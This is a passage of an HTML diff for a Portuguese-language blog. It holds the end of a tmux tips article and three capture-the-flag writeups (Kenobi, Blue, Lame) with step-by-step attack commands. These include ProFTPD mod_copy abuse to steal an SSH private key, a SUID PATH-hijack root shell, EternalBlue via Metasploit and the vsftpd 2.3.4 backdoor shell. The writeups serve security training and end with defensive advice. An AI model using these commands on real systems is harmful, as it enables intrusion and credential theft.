+              <li>Use o modo de cópia do tmux (<code>Prefix + [</code>) para rolar e copiar texto</li>
+              <li>Experimente plugins como <code>tmux-resurrect</code> para restaurar sessões após reinicialização</li>
+            </ul>
+
+            <div class="bg-yellow-50 p-4 rounded-lg my-6">
+              <div class="flex">
+                <div class="flex-shrink-0">
+                  <i data-lucide="lightbulb" class="w-5 h-5 text-yellow-400"></i>
+                </div>
+                <div class="ml-3">
+                  <h3 class="text-sm font-medium text-yellow-800">Dica Pro</h3>
+                  <div class="mt-2 text-sm text-yellow-700">
+                    <p>Use <code>Prefix + Q</code> para mostrar rapidamente os números dos painéis e depois digite o número para pular diretamente para aquele painel.</p>
+                  </div>
+                </div>
+              </div>
+            </div>
+
+            <h2>Conclusão</h2>
+            <p>O tmux é uma ferramenta indispensável para qualquer pessoa que trabalhe com servidores ou passe muito tempo no terminal. Com um pouco de prática, você descobrirá que pode aumentar significativamente sua produtividade e eficiência.</p>
+
+            <div class="mt-8 pt-6 border-t border-gray-200">
+              <h3 class="text-lg font-semibold mb-4">Comentários</h3>
+              <div id="comments-section" class="space-y-4">
+                <div class="bg-gray-50 p-4 rounded-lg">
+                  <p class="text-gray-500 text-sm">Nenhum comentário ainda. Seja o primeiro a comentar!</p>
+                </div>
+              </div>
+
+              <form id="comment-form" class="mt-6">
+                <div class="mb-4">
+                  <label for="comment-name" class="block text-sm font-medium text-gray-700 mb-1">Nome</label>
+                  <input type="text" id="comment-name" class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900">
+                </div>
+                <div class="mb-4">
+                  <label for="comment-text" class="block text-sm font-medium text-gray-700 mb-1">Comentário</label>
+                  <textarea id="comment-text" rows="3" class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900"></textarea>
+                </div>
+                <button type="submit" class="bg-indigo-600 hover:bg-indigo-700 text-white font-medium py-2 px-4 rounded-md transition-colors">
+                  Enviar Comentário
+                </button>
+              </form>
+            </div>
+          </article>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-writeups-kenobi">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <nav class="flex mb-6 text-sm text-gray-500">
+            <a href="#writeups" class="nav-link hover:text-indigo-600">Writeups</a>
+            <span class="mx-2">/</span>
+            <span>Sala Kenobi</span>
+          </nav>
+
+          <article class="prose max-w-2xl mx-auto">
+            <header class="mb-8">
+              <div class="flex justify-between items-center">
+                <h1 class="text-3xl md:text-4xl font-bold mb-4">Writeup: Sala Kenobi</h1>
+                <span class="text-sm font-medium bg-green-100 text-green-800 px-3 py-1 rounded-full">Fácil</span>
+              </div>
+              <div class="flex items-center text-sm text-gray-500">
+                <span>Publicado em 10 de Junho, 2023</span>
+                <span class="mx-2">•</span>
+                <span>15 min de leitura</span>
+              </div>
+            </header>
+
+            <div class="article-actions flex justify-between items-center mb-8 py-4 border-t border-b border-gray-200">
+              <div class="flex items-center space-x-4">
+                <button id="reading-mode-toggle" class="flex items-center text-sm text-gray-500 hover:text-indigo-600">
+                  <i data-lucide="book-open" class="w-4 h-4 mr-1"></i>
+                  Modo leitura
+                </button>
+                <button id="favorite-article" class="favorite-btn flex items-center text-sm text-gray-500 hover:text-yellow-500" data-article-id="writeups-kenobi">
+                  <i data-lucide="star" class="w-4 h-4 mr-1"></i>
+                  Favoritar
+                </button>
+              </div>
+              <div class="flex items-center space-x-2">
+                <button class="social-share-btn text-gray-500 hover:text-blue-600" data-network="twitter">
+                  <i class="fab fa-twitter"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-blue-800" data-network="linkedin">
+                  <i class="fab fa-linkedin"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-gray-800" data-network="copy">
+                  <i data-lucide="link" class="w-4 h-4"></i>
+                </button>
+              </div>
+            </div>
+
+            <div class="bg-red-50 p-4 rounded-lg my-6">
+              <div class="flex">
+                <div class="flex-shrink-0">
+                  <i data-lucide="shield-alert" class="w-5 h-5 text-red-400"></i>
+                </div>
+                <div class="ml-3">
+                  <h3 class="text-sm font-medium text-red-800">Aviso Legal</h3>
+                  <div class="mt-2 text-sm text-red-700">
+                    <p>Este conteúdo é apenas para fins educacionais. Não realize testes de penetração em sistemas sem permissão explícita.</p>
+                  </div>
+                </div>
+              </div>
+            </div>
+
+            <p>A sala Kenobi no TryHackMe é uma máquina Linux de dificuldade fácil que explora vulnerabilidades comuns em servidores Linux, incluindo configurações incorretas do Samba e uma versão vulnerável do ProFTPD. Neste writeup, vamos percorrer o processo completo de exploração.</p>
+
+            <h2>Reconhecimento Inicial</h2>
+            <p>Começamos com um scan de portas usando o Nmap para identificar serviços ativos:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">nmap -sC -sV -oA kenobi 10.10.10.10</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Resultados do scan:</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-text">PORT     STATE SERVICE     VERSION
+21/tcp   open  ftp         ProFTPD 1.3.5
+22/tcp   open  ssh         OpenSSH 7.2p2 Ubuntu 4ubuntu2.7 (Ubuntu Linux; protocol 2.0)
+80/tcp   open  http        Apache httpd 2.4.18 ((Ubuntu))
+111/tcp  open  rpcbind     2-4 (RPC #100000)
+139/tcp  open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+445/tcp  open  netbios-ssn Samba smbd 3.X - 4.X (workgroup: WORKGROUP)
+2049/tcp open  nfs_acl     2-3 (RPC #100227)</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Enumeração do Samba</h2>
+            <p>Vamos enumerar as shares do Samba usando o comando <code>smbclient</code>:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">smbclient -L //10.10.10.10</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Isso revela uma share chamada <code>anonymous</code> que permite acesso sem senha. Vamos acessá-la:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">smbclient //10.10.10.10/anonymous</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Dentro da share, encontramos um arquivo <code>log.txt</code> que contém informações úteis, incluindo:</p>
+            <ul>
+              <li>Informações sobre a geração de chaves SSH</li>
+              <li>Paths importantes do sistema</li>
+              <li>Informações sobre o serviço ProFTPD</li>
+            </ul>
+
+            <h2>Explorando o ProFTPD</h2>
+            <p>O scan do Nmap mostrou que o ProFTPD versão 1.3.5 está rodando. Esta versão é vulnerável ao mod_copy, que permite operações de cópia arbitrárias.</p>
+
+            <p>Primeiro, vamos verificar se o mod_copy está habilitado conectando via netcat:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">nc 10.10.10.10 21
+220 ProFTPD 1.3.5 Server (ProFTPD Default Installation) [10.10.10.10]
+SITE CPFR /etc/passwd
+350 File or directory exists, ready for destination name
+SITE CPTO /var/www/html/test.txt
+250 Copy successful</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Isso confirma que podemos copiar arquivos do sistema para o diretório web. Vamos copiar a chave privada SSH:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">SITE CPFR /home/kenobi/.ssh/id_rsa
+350 File or directory exists, ready for destination name
+SITE CPTO /var/www/html/id_rsa
+250 Copy successful</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Agora podemos baixar a chave SSH através do servidor web:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">wget http://10.10.10.10/id_rsa</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Altere as permissões da chave e conecte-se via SSH:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">chmod 600 id_rsa
+ssh -i id_rsa kenobi@10.10.10.10</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Escalação de Privilégios</h2>
+            <p>Uma vez conectado como o usuário kenobi, procuramos por formas de escalar privilégios. Verificamos os binários com permissão SUID:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">find / -perm -u=s -type f 2>/dev/null</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Isso revela que o <code>/usr/bin/menu</code> tem a flag SUID setada. Ao executá-lo, vemos um menu simples:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-text">***************************************
+1. status check
+2. kernel version
+3. ifconfig
+** Enter your choice :</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Vamos analisar o binário para entender como ele funciona:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">strings /usr/bin/menu</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>As strings revelam que o binário está chamando comandos sem usar o caminho absoluto, o que nos permite explorar uma vulnerabilidade de hijacking de PATH.</p>
+
+            <p>Vamos criar um arquivo malicioso chamado <code>curl</code> em um diretório que controlamos:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">echo '/bin/sh' > /tmp/curl
+chmod +x /tmp/curl</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Agora alteramos o PATH para que nosso diretório tenha prioridade:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">export PATH=/tmp:$PATH</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Ao executar o menu e escolher a opção que chama o curl, nosso script malicioso será executado com permissões de root:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">/usr/bin/menu</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Escolhemos a opção 1 (status check) e ganhamos um shell como root!</p>
+
+            <h2>Capturando as Flags</h2>
+            <p>Agora podemos capturar as flags de user e root:</p>
+
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash"># User flag
+cat /home/kenobi/user.txt
+THM{user_flag_hash}
+
+# Root flag
+cat /root/root.txt
+THM{root_flag_hash}</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Conclusão</h2>
+            <p>A sala Kenobi demonstra várias vulnerabilidades comuns:</p>
+            <ol>
+              <li>Configuração inadequada do Samba (share anonymous)</li>
+              <li>Versão vulnerável do ProFTPD com mod_copy habilitado</li>
+              <li>Binário SUID com vulnerabilidade de hijacking de PATH</li>
+            </ol>
+
+            <p>Proteções contra esses ataques incluem:</p>
+            <ul>
+              <li>Não permitir acesso anônimo a shares de rede</li>
+              <li>Manter software atualizado e desabilitar módulos desnecessários</li>
+              <li>Usar caminhos absolutos em scripts e binários SUID</li>
+              <li>Auditar regularmente permissões de arquivos e binários SUID</li>
+            </ul>
+
+            <div class="mt-8 pt-6 border-t border-gray-200">
+              <h3 class="text-lg font-semibold mb-4">Comentários</h3>
+              <div id="comments-section" class="space-y-4">
+                <div class="bg-gray-50 p-4 rounded-lg">
+                  <p class="text-gray-500 text-sm">Nenhum comentário ainda. Seja o primeiro a comentar!</p>
+                </div>
+              </div>
+
+              <form id="comment-form" class="mt-6">
+                <div class="mb-4">
+                  <label for="comment-name" class="block text-sm font-medium text-gray-700 mb-1">Nome</label>
+                  <input type="text" id="comment-name" class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900">
+                </div>
+                <div class="mb-4">
+                  <label for="comment-text" class="block text-sm font-medium text-gray-700 mb-1">Comentário</label>
+                  <textarea id="comment-text" rows="3" class="w-full px-4 py-2 border border-gray-300 rounded-md focus:ring-2 focus:ring-indigo-500 focus:border-indigo-500 bg-white text-gray-900"></textarea>
+                </div>
+                <button type="submit" class="bg-indigo-600 hover:bg-indigo-700 text-white font-medium py-2 px-4 rounded-md transition-colors">
+                  Enviar Comentário
+                </button>
+              </form>
+            </div>
+          </article>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-writeups-blue">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <nav class="flex mb-6 text-sm text-gray-500">
+            <a href="#writeups" class="nav-link hover:text-indigo-600">Writeups</a>
+            <span class="mx-2">/</span>
+            <span>Sala Blue</span>
+          </nav>
+
+          <article class="prose max-w-2xl mx-auto">
+            <header class="mb-8">
+              <div class="flex justify-between items-center">
+                <h1 class="text-3xl md:text-4xl font-bold mb-4">Writeup: Sala Blue</h1>
+                <span class="text-sm font-medium bg-green-100 text-green-800 px-3 py-1 rounded-full">Fácil</span>
+              </div>
+              <div class="flex items-center text-sm text-gray-500">
+                <span>Publicado em 18 de Julho, 2023</span>
+                <span class="mx-2">•</span>
+                <span>10 min de leitura</span>
+              </div>
+            </header>
+
+            <div class="article-actions flex justify-between items-center mb-8 py-4 border-t border-b border-gray-200">
+              <div class="flex items-center space-x-4">
+                <button id="reading-mode-toggle" class="flex items-center text-sm text-gray-500 hover:text-indigo-600">
+                  <i data-lucide="book-open" class="w-4 h-4 mr-1"></i>
+                  Modo leitura
+                </button>
+                <button id="favorite-article" class="favorite-btn flex items-center text-sm text-gray-500 hover:text-yellow-500" data-article-id="writeups-blue">
+                  <i data-lucide="star" class="w-4 h-4 mr-1"></i>
+                  Favoritar
+                </button>
+              </div>
+              <div class="flex items-center space-x-2">
+                <button class="social-share-btn text-gray-500 hover:text-blue-600" data-network="twitter">
+                  <i class="fab fa-twitter"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-blue-800" data-network="linkedin">
+                  <i class="fab fa-linkedin"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-gray-800" data-network="copy">
+                  <i data-lucide="link" class="w-4 h-4"></i>
+                </button>
+              </div>
+            </div>
+
+            <p>A sala "Blue" é uma máquina Windows clássica, famosa por ser vulnerável ao exploit MS17-010, também conhecido como EternalBlue. Este writeup detalha o processo de exploração para obter acesso de administrador.</p>
+
+            <h2>Reconhecimento</h2>
+            <p>O primeiro passo é um scan completo com o Nmap para identificar as portas e serviços abertos.</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">nmap -sV -sC -T4 10.10.10.40</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+            <p>O scan revela várias portas abertas, sendo a mais interessante a porta 445 (SMB). O Nmap também pode ter executado scripts que indicam a vulnerabilidade MS17-010.</p>
+
+            <h2>Exploração com Metasploit</h2>
+            <p>A maneira mais direta de explorar o EternalBlue é usando o Metasploit Framework.</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">msfconsole
+search eternalblue
+use exploit/windows/smb/ms17_010_eternalblue
+set RHOSTS 10.10.10.40
+exploit</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+            <p>Após a execução bem-sucedida do exploit, uma sessão de Meterpreter é aberta, nos dando controle total sobre a máquina com privilégios de <code>NT AUTHORITY\SYSTEM</code>.</p>
+
+            <h2>Capturando as Flags</h2>
+            <p>Com acesso de administrador, navegar até os diretórios dos usuários e do administrador para encontrar as flags é trivial.</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash"># User flag
+type C:\Users\Jon\Desktop\user.txt.txt
+
+# Root/Admin flag
+type C:\Users\Administrator\Desktop\root.txt.txt</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <h2>Conclusão</h2>
+            <p>A sala Blue é um excelente exemplo da importância de manter os sistemas operacionais atualizados. Uma única vulnerabilidade crítica não corrigida pode levar à comprometimento total do sistema.</p>
+          </article>
+        </div>
+      </div>
+    </template>
+
+    <template id="page-writeups-lame">
+      <div class="page-content p-6 md:p-10">
+        <div class="max-w-4xl mx-auto">
+          <nav class="flex mb-6 text-sm text-gray-500">
+            <a href="#writeups" class="nav-link hover:text-indigo-600">Writeups</a>
+            <span class="mx-2">/</span>
+            <span>Sala Lame</span>
+          </nav>
+
+          <article class="prose max-w-2xl mx-auto">
+            <header class="mb-8">
+              <div class="flex justify-between items-center">
+                <h1 class="text-3xl md:text-4xl font-bold mb-4">Writeup: Sala Lame</h1>
+                <span class="text-sm font-medium bg-yellow-100 text-yellow-800 px-3 py-1 rounded-full">Médio</span>
+              </div>
+              <div class="flex items-center text-sm text-gray-500">
+                <span>Publicado em 05 de Agosto, 2023</span>
+                <span class="mx-2">•</span>
+                <span>8 min de leitura</span>
+              </div>
+            </header>
+
+            <div class="article-actions flex justify-between items-center mb-8 py-4 border-t border-b border-gray-200">
+              <div class="flex items-center space-x-4">
+                <button id="reading-mode-toggle" class="flex items-center text-sm text-gray-500 hover:text-indigo-600">
+                  <i data-lucide="book-open" class="w-4 h-4 mr-1"></i>
+                  Modo leitura
+                </button>
+                <button id="favorite-article" class="favorite-btn flex items-center text-sm text-gray-500 hover:text-yellow-500" data-article-id="writeups-lame">
+                  <i data-lucide="star" class="w-4 h-4 mr-1"></i>
+                  Favoritar
+                </button>
+              </div>
+              <div class="flex items-center space-x-2">
+                <button class="social-share-btn text-gray-500 hover:text-blue-600" data-network="twitter">
+                  <i class="fab fa-twitter"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-blue-800" data-network="linkedin">
+                  <i class="fab fa-linkedin"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-gray-800" data-network="copy">
+                  <i data-lucide="link" class="w-4 h-4"></i>
+                </button>
+              </div>
+            </div>
+
+            <p>Lame é uma máquina Linux conhecida por ter serviços desatualizados e vulneráveis. Este writeup foca na exploração de um backdoor na versão do VSFTPD para obter acesso root.</p>
+
+            <h2>Reconhecimento</h2>
+            <p>Iniciamos com um scan de portas usando Nmap para descobrir os serviços em execução.</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">nmap -sV -p- 10.10.10.3</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+            <p>O resultado mais promissor é a porta 21, rodando <code>vsftpd 2.3.4</code>. Esta versão específica é infame por conter um backdoor que pode ser acionado por um login malicioso.</p>
+
+            <h2>Exploração do VSFTPD</h2>
+            <p>O backdoor na versão 2.3.4 do vsftpd abre um shell na porta 6200 se o nome de usuário terminar com `:)`.</p>
+
+            <p>Podemos tentar nos conectar com um cliente FTP, como o `netcat`:</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">nc 10.10.10.3 21
+USER user:)
+PASS password</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+
+            <p>Após enviar esses comandos, o backdoor deve ser ativado. Agora, podemos nos conectar ao shell na porta 6200 em um novo terminal:</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">nc 10.10.10.3 6200
+whoami
+# root</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+            <p>A conexão nos dá um shell interativo com privilégios de root instantaneamente.</p>
+
+            <h2>Conclusão</h2>
+            <p>A máquina Lame reforça a importância de usar software de fontes confiáveis e manter os serviços sempre atualizados. Um único serviço vulnerável, especialmente um com um backdoor conhecido, pode comprometer completamente a segurança de um servidor.</p>
+          </article>
+        </div>
+      </div>
+    </template>
+
+  </div>
+
+</body>
+
+</html>
